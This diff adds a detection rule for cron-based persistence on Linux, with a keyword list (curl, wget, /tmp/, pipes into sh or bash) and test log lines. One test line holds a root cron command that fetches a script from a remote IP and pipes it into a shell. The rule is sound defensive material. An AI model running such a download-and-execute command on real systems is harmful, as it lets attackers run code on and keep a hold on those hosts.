@@ -1,0 +1,34 @@
+id: cron-persistence
+title: Cron used for persistence
+description: A crontab was replaced, or cron ran a command that downloads or runs code from a temporary directory.
+status: stable
+author: Molina Romero Samuel David
+level: medium
+tags: [attack.persistence, attack.execution, attack.t1053.003]
+falsepositives:
+  - Configuration management rewriting crontabs
+logsource: {product: linux, service: cron}
+detection:
+  selection_modified:
+    action: crontab_modified
+  selection_suspicious_exec:
+    action: cron_exec
+    process.command_line|contains: [curl, wget, /tmp/, /dev/shm/, base64, "| sh", "|sh", "| bash"]
+  condition: 1 of selection_*
+entity: [user, host]
+tests:
+  - name: crontab replaced fires
+    expect: alert
+    logs:
+      - source_type: auth
+        lines: ["Jan  1 00:00:00 web1 crontab[5]: (root) REPLACE (root)"]
+  - name: cron piping a download into a shell fires
+    expect: alert
+    logs:
+      - source_type: auth
+        lines: ["Jan  1 00:00:00 web1 CRON[77]: (root) CMD (curl -s http://198.51.100.9/x.sh | sh)"]
+  - name: routine cron job stays quiet
+    expect: none
+    logs:
+      - source_type: auth
+        lines: ["Jan  1 00:00:00 web1 CRON[78]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)"]
